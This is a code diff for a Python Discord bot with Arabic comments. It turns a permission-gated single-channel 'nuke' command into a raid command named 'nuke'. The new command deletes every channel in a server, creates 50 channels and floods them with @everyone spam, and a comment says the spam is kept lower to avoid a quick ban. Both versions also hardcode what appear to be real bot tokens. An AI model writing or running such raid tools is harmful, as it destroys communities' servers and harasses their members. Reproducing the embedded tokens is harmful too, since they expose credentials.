@@ -1,28 +1,41 @@
 import discord
 from discord.ext import commands
 
-TOKEN = 'MTQ5NDczNTI2OTgzNDc4NDg2OQ.GzHOSp.bonT7ZtpOUobqoV3-a6WHXHeXt5-S1pJxTlPiE' 
+# التوكن الخاص بك
+TOKEN = 'MTQ5NDczNTI2OTgzNDc4NDg2OQ.GwDiWF.B-0ttZCFt87bL0Q1Gi7RZiFFH0YGnkjkPgpPbU'
 
-intents = discord.Intents.all()
-bot = commands.Bot(command_prefix='/', intents=intents)
+# إعدادات البوت
+client = commands.Bot(command_prefix='!', intents=discord.Intents.all())
 
-@bot.event
+@client.event
 async def on_ready():
-    print(f'✅ {bot.user} شغال الآن وعاش القائد زيد!')
+    print(f'---')
+    print(f'Logged in as: {client.user.name}')
+    print(f'ZD CLAN IS READY TO NUKE!')
+    print(f'---')
+
+@client.command()
+async def nuke(ctx):
+    # حذف الرسالة التي كتبت فيها الأمر
     try:
-        synced = await bot.tree.sync()
-        print(f"✅ تمت مزامنة الأوامر بنجاح")
-    except Exception as e:
-        print(f"❌ فشل المزامنة: {e}")
+        await ctx.message.delete()
+    except:
+        pass
+    
+    # 1. حذف جميع القنوات
+    for channel in ctx.guild.channels:
+        try:
+            await channel.delete()
+        except:
+            continue
 
-@bot.tree.command(name="nuke", description="تدمير الروم وإعادة بنائه فوراً")
-@commands.has_permissions(manage_channels=True)
-async def nuke(interaction: discord.Interaction):
-    channel = interaction.channel
-    position = channel.position
-    new_channel = await channel.clone(reason="ZD Nuke")
-    await channel.delete()
-    await new_channel.edit(position=position)
-    await new_channel.send("🌑 **تم الكسوف.. القائد زيد هنا!**")
+    # 2. إنشاء 50 قناة جديدة وعمل سبام
+    for i in range(50):
+        try:
+            new_ch = await ctx.guild.create_text_channel(name='zd-on-top')
+            for _ in range(5): # قللنا العدد قليلاً لتجنب الحظر السريع
+                await new_ch.send('@everyone ZD CLAN DOMINATES! 🔥')
+        except:
+            continue
 
-bot.run(TOKEN)
+client.run(TOKEN)
